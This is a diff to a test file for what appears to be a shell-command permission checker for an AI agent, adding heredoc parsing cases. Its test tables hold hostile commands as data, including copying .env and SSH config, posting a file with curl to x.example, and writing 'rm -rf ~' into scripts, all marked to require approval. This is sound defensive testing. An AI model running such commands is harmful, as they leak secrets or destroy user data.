@@ -100,7 +100,7 @@ describe("what a rule allows in it", () => {
     ["touch S/link.txt", "judge"], ["touch S/nowhere", "judge"], ["mkdir -p S/out/x", "judge"], ["cp a.txt S/out", "judge"], ["cp a.txt S/d", "judge"], ["cp a.txt S/link.txt", "judge"], ["cp a.txt S/second.txt", "judge"], ["ls | tee S/x b.txt", "judge"], ["cp -t. S/b.txt S/x", "judge"], ["touch -r. S/x", "judge"], ["mkdir -m777 S/x", "judge"],
     ["mv a.txt S/x", "judge"], ["mv S/b.txt x", "judge"], ["mv S/d S/e && touch S/e/back/x", "judge"], ["mv S/d S/e; cat a.txt > S/e/back/x", "judge"],
     ["cat .env > S/x", "ask"], ["cp .env S/x", "ask"], ["cp ~/.ssh/config S/x", "ask"], ["cat ~/.ssh/config > S/x", "ask"], ["ssh host ls > S/x", "ask"], ["cat a.txt > S/.ssh/config", "ask"], ["git push --force > S/x", "ask"], ["curl -d @a.txt https://x.example > S/x", "ask"],
-    ["cat <<'EOF' > S/x.sh\nrm -rf ~\nEOF", "ask"], ["echo 'rm -rf ~' > S/x.sh", "ask"], ["echo 'rm -rf ~' | tee S/x.sh", "ask"], ["echo 'rm -rf ~' | cat > S/x.sh", "ask"], ["mkdir S/n && echo 'rm -rf ~' > S/n/x.sh", "ask"], ["touch S/x 'rm -rf x' && ls | sh", "ask"], ["cat a.txt > S/x # > b", "judge"], ["cat a.txt > S/x &", "judge"],
+    ["cat <<'EOF' > S/x.sh\nrm -rf ~\nEOF", "ask"], ["echo 'rm -rf ~' > S/x.sh", "ask"], ["echo 'rm -rf ~' | tee S/x.sh", "ask"], ["echo 'rm -rf ~' | cat > S/x.sh", "ask"], ["mkdir S/n && echo 'rm -rf ~' > S/n/x.sh", "ask"], ["touch S/x 'rm -rf x' && ls | sh", "ask"], ["cat <<'cat' > S/x.sh\nls\ncat", "judge"], ["cat a.txt > S/x # > b", "judge"], ["cat a.txt > S/x &", "judge"],
   ];
   for (const [line, wanted] of [...lines, ...attacks]) {
     test(line, async () => {
@@ -150,7 +150,8 @@ describe("what a file in it does when it runs", () => {
   test("the judge learns where the output goes only when Nod has checked it", () => {
     const { scratch, request } = place();
     expect(judgePrompt(request(`make > ${scratch}/x`))).toContain(`"outputs":["${scratch}/x"]`);
-    for (const line of [`make > ${scratch}/out/x`, `make > ${scratch}/x > b`, "make > /tmp/x", `make ${scratch}/x`, `cat <<E > ${scratch}/x\n'\nE\nmake > b #'`]) expect([line, judgePrompt(request(line)).includes("outputs")]).toEqual([line, false]);
+    for (const line of [`cat > ${scratch}/x <<'E'\nprint("a > b; it's $(c)")\nE`, `cat <<'E' > ${scratch}/x\nE\n`]) expect([line, judgePrompt(request(line)).includes(`"outputs":["${scratch}/x"]`)]).toEqual([line, true]);
+    for (const line of [`make > ${scratch}/out/x`, `make > ${scratch}/x > b`, "make > /tmp/x", `make ${scratch}/x`, `cat > ${scratch}/x <<'E'\nE\nmake > b\nE`, `cat > ${scratch}/x <<'E'\na\nE\nmake > b`, `cat > ${scratch}/x <<'E' > b\na\nE`, `cat <<E > ${scratch}/x\n'\nE\nmake > b #'`]) expect([line, judgePrompt(request(line)).includes("outputs")]).toEqual([line, false]);
   });
 });
 
